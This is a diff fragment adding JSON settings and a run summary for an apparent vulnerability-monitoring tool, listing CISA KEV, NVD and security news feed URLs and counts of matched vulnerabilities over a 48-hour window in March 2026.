+    "cisa_kev_url": "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json",
+    "community_kev_url": "https://kevin.gtfkd.com/kev",
+    "network_enabled": true,
+    "nvd_api_base": "https://services.nvd.nist.gov/rest/json/cves/2.0",
+    "rss_feeds": [
+      "https://gbhackers.com/feed/",
+      "https://www.bleepingcomputer.com/feed/",
+      "https://thehackernews.com/feeds/posts/default",
+      "https://www.securityweek.com/feed",
+      "https://advisories.ncsc.nl/rss/advisories",
+      "https://filestore.fortinet.com/fortiguard/rss/ir.xml",
+      "https://www.exploit-db.com/rss.xml",
+      "https://www.zerodayinitiative.com/rss/upcoming/",
+      "https://www.zerodayinitiative.com/rss/published/"
+    ]
+  },
+  "summary": {
+    "excluded_software": 0,
+    "kev_hits": 3,
+    "modified": 53,
+    "new": 13,
+    "nvd_modified_total": 1595,
+    "nvd_published_total": 863,
+    "rss_discovered": 23,
+    "rss_hits_total": 322,
+    "total_matches": 66,
+    "vendor_skipped": 2451
+  },
+  "window": {
+    "end": "2026-03-26T09:04:18+00:00",
+    "hours": 48,
+    "start": "2026-03-24T09:04:18+00:00"
+  }
+}
